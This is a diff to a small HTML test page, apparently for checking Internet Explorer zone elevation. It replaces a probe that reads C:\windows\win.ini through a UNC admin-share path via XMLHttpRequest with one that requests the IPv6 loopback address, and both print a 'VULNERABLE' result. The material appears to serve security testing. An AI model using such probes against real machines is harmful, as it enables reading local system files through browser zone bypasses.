@@ -4,19 +4,18 @@
     <meta http-equiv="X-UA-Compatible" content="IE=11">
 </head>
 <body>
-    <h1>Zone Elevation Test - UNC Path</h1>
+    <h1>Zone Elevation Test - IPv6</h1>
     <script>
-        // محاولة الوصول عبر UNC path (قد يُصنف كـ Intranet)
+        // بعض إصدارات IE تعامل IPv6 loopback كـ Local
         try {
             var xhr = new XMLHttpRequest();
-            xhr.open("GET", "file://\\\\127.0.0.1\\c$\\windows\\win.ini", false);
+            xhr.open("GET", "http://[::1]/", false);
             xhr.send();
             if (xhr.status === 200) {
-                document.write("<p style='color:red'>VULNERABLE: Local file access via UNC!</p>");
-                document.write("<pre>" + xhr.responseText + "</pre>");
+                document.write("<p style='color:red'>VULNERABLE: IPv6 loopback accessible!</p>");
             }
         } catch (e) {
-            document.write("<p>UNC blocked: " + e.message + "</p>");
+            document.write("<p>IPv6 blocked: " + e.message + "</p>");
         }
     </script>
 </body>
